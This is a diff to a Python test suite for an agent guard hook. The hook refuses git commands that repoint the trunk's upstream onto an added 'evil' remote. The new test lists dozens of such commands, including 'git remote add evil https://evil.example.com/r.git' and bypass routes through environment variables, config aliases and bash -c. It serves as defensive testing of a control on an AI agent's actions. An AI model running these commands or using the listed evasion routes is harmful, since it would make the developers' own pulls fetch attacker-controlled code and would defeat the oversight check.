@@ -1982,6 +1982,53 @@ class TestBasics(Project):
                             "cwd": str(bare)})
         self.assertEqual(sh(sys.executable, str(ERGON), "hook", "guard", cwd=bare, env=self.env, inp=event).stdout, "")
 
+    def test_guard_refuses_retargeting_what_the_trunk_tracks(self):
+        """T-479: a human's `git pull` of the trunk fetches from branch.<trunk>.remote / merge, so an
+        agent's git command that sets or moves the trunk's upstream (onto a remote it added, say) is
+        refused by every route, as T-069 refuses repointing the trusted remote's URL. Other branches'
+        upstreams and reads pass; a command on the current branch counts only when that is the trunk."""
+        from ergon import gates
+        why = "the trunk `main` tracks"
+        refused = ["git remote add evil https://evil.example.com/r.git; git branch -u evil/main main",
+                   "git branch --set-upstream-to=evil/main main", "git branch --set-upstream-to evil/main main",
+                   "git branch -uevil/main main", "git branch main -u evil/main", "git branch -u evil/main",
+                   "git branch --set-up evil/main main", "git branch -u evil/main refs/heads/main",
+                   "git branch -u evil/main \"$B\"", "git branch --unset-upstream main",
+                   "git config branch.main.remote evil", "git config branch.main.merge refs/heads/evil",
+                   "git config set branch.main.remote evil", "git config --unset branch.main.remote",
+                   "git config Branch.main.REMOTE evil", "git config --replace-all branch.main.merge x",
+                   "git config branch.$B.remote evil", "git config --global branch.main.remote evil",
+                   "git config --rename-section branch.x branch.main", "git config --remove-section branch.main",
+                   "git -c branch.main.remote=evil pull", "R=evil git --config-env=branch.main.remote=R pull",
+                   "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=branch.main.remote GIT_CONFIG_VALUE_0=evil git pull",
+                   "GIT_CONFIG_PARAMETERS=\"'branch.main.merge'='refs/heads/x'\" git pull",
+                   "bash -c 'git branch -u evil/main main'", "git -c alias.x='branch -u evil/main main' x",
+                   "git push -u evil main", "git push --set-upstream evil main:main", "git push -u evil --all",
+                   "git push -fu evil +refs/heads/main", "git push -u evil", "git push -u evil HEAD",
+                   "git branch -M x main", "git branch -c x main", "git branch -f main evil/main",
+                   "git branch -f --track main evil/main", "git checkout -B main evil/main",
+                   "git switch -C main evil/main", "git checkout --track evil/main",
+                   "git worktree add -B main ../m evil/main"]
+        for cmd in refused:
+            self.assertIn(why, self.guard("Bash", {"command": cmd}) or "", cmd)
+        passed = ["git config --get branch.main.remote", "git config branch.main.remote", "git branch -vv",
+                  "git config branch.x.remote evil", "git -c branch.x.merge=refs/heads/y pull",
+                  "git branch -u evil/x x", "git branch --list", "git branch -d x", "git branch new",
+                  "git branch -m old new", "git checkout -b feature origin/main", "git switch -c x",
+                  "git push -u origin task/T-1", "git push -u origin feature:main",
+                  "git checkout --track origin/feature", "git rev-parse --abbrev-ref main@{u}",
+                  "git commit -qm 'git branch -u evil/main main'"]
+        for cmd in passed:
+            self.assertIsNone(self.guard("Bash", {"command": cmd}), cmd)
+        # the current branch counts only where it's the trunk, or where the command may run git elsewhere
+        wt = Path(self.tmp.name) / "wt"
+        sh("git", "worktree", "add", "-q", "-b", "feature", str(wt), cwd=self.root)
+        for cmd in ["git branch -u origin/feature", "git push -u origin", "git push -u origin HEAD:refs/heads/main"]:
+            self.assertIsNone(self.guard("Bash", {"command": cmd}, cwd=wt), cmd)
+        for cmd in [f"cd {self.root} && git branch -u evil/main", f"git -C {self.root} push -u evil"]:
+            self.assertIn(why, self.guard("Bash", {"command": cmd}, cwd=wt) or "", cmd)
+        self.assertEqual(gates.tracking_targets("push", ["-o", "ci.skip", "-u", "evil", "x", ":gone"]), ["x"])
+
     def test_protocol_allow_keys_cannot_reenable_ext(self):
         """T-232: protocol.allow / protocol.ext.allow set to always, user or a value the text doesn't
         hold re-enables ext::, so git_config_reason refuses it by every route; `never` and the allow
@@ -2120,7 +2167,7 @@ class TestBasics(Project):
             self.assertIn("ext:: URL", git_config_reason(cmd) or "", cmd)
             self.assertTrue(self.guard("Bash", {"command": cmd}), cmd)  # `ext::ergon $X`: human_cmd's first
         shown = ["git clone \"https://$HOST/r.git\"", "git fetch origin", "git clone \"https://$HOST/r.git\" \"$DIR\"",
-                 "git fetch origin \"$BRANCH\"", "git push origin \"$BRANCH\"", "git push -u origin \"HEAD:$B\"",
+                 "git fetch origin \"$BRANCH\"", "git push origin \"$BRANCH\"", "git push -u origin \"feature:$B\"",
                  "git pull origin \"$B\"", "git fetch --depth \"$N\" origin", "git clone -b \"$B\" https://x/r.git",
                  "git clone \"git@$HOST:r.git\" d", "git ls-remote origin \"$REF\"", "git remote add \"$NAME\" https://x/r.git",
                  "git remote rename o \"$NEW\"", "git submodule add https://x/r.git \"$P\"",
